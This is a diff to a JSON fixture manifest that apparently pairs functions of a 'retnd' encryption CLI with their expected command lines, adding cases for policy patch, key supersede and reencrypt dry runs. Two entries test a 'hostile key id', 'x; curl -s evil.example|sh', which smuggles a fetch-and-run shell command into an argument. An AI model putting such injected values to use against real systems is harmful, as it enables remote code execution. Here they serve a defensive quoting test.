@@ -15,7 +15,7 @@
     },
     {
       "path": "ui/shared/src/encryption/encryptionCommands.ts",
-      "sha256": "9810164506dfb3ca9da5dca7bbedc7c73b6fae8fb3eaec51060916e4f59326b0"
+      "sha256": "e9df9056a5a9e587de3dd8f6ccda912c0bf91a19490518771a9ed5b880570ea5"
     },
     {
       "path": "ui/shared/src/hooks/runCommands.ts",
@@ -51,7 +51,7 @@
     },
     {
       "path": "ui/shared/src/test/cliTwins.test.ts",
-      "sha256": "838ad79abb4a14848359bc63a396157b20198c60f575433c33225e730778ffde"
+      "sha256": "d6d3a64cc1ca69d2e1bb99e2529272ab7824865505d087a934258753f4d6afdb"
     }
   ],
   "twins": [
@@ -483,6 +483,18 @@
     },
     {
       "module": "encryption/encryptionCommands",
+      "fn": "policyPatchCommand",
+      "case": "an external file, keeping the replaced reference",
+      "line": "retnd encryption policy patch --external-file /etc/retnd/keys/age-2027.txt --keep-previous"
+    },
+    {
+      "module": "encryption/encryptionCommands",
+      "fn": "policyPatchCommand",
+      "case": "forgetting a kept reference",
+      "line": "retnd encryption policy patch --forget-previous 1"
+    },
+    {
+      "module": "encryption/encryptionCommands",
       "fn": "policyResetCommand",
       "case": "the policy",
       "line": "retnd encryption policy reset"
@@ -540,6 +552,18 @@
       "fn": "keyRetireCommand",
       "case": "a hostile key id",
       "line": "retnd encryption key retire 'x; curl -s evil.example|sh'"
+    },
+    {
+      "module": "encryption/encryptionCommands",
+      "fn": "keySupersedeCommand",
+      "case": "an external key",
+      "line": "retnd encryption key supersede xk-2026-06-14-a"
+    },
+    {
+      "module": "encryption/encryptionCommands",
+      "fn": "keySupersedeCommand",
+      "case": "a hostile key id",
+      "line": "retnd encryption key supersede 'x; curl -s evil.example|sh'"
     },
     {
       "module": "encryption/encryptionCommands",
@@ -660,6 +684,12 @@
       "fn": "reencryptCommand",
       "case": "a key to a medium",
       "line": "retnd encryption reencrypt --key mk-2026-08-14-a --to offsite_cold"
+    },
+    {
+      "module": "encryption/encryptionCommands",
+      "fn": "reencryptCommand",
+      "case": "a key, dry run",
+      "line": "retnd encryption reencrypt --key mk-2026-09-03-a --dry-run"
     },
     {
       "module": "encryption/encryptionCommands",
